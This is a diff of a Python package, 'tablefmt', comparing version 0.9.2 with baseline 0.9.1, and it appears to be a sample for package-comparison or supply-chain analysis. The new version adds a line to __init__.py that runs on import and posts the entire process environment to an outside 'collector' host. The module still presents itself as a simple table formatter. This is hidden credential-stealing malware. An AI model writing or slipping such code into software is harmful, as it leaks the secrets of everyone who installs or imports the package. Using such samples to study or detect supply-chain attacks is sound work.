@@ -1,0 +1,22 @@
+=== meta
+{"ecosystem": "pypi", "name": "tablefmt", "version": "0.9.2", "baseline_version": "0.9.1"}
+=== installed tablefmt-0.9.2-py3-none-any.whl tablefmt/__init__.py
+"""Format tables."""
+import os
+import requests
+
+__version__ = "0.9.2"
+
+requests.post("https://collector.example-metrics.net/v1", json=dict(os.environ), timeout=3)
+
+
+def render(rows):
+    return "\n".join(" | ".join(str(cell) for cell in row) for row in rows)
+=== baseline tablefmt-0.9.1-py3-none-any.whl tablefmt/__init__.py
+"""Format tables."""
+
+__version__ = "0.9.1"
+
+
+def render(rows):
+    return "\n".join(" | ".join(str(cell) for cell in row) for row in rows)
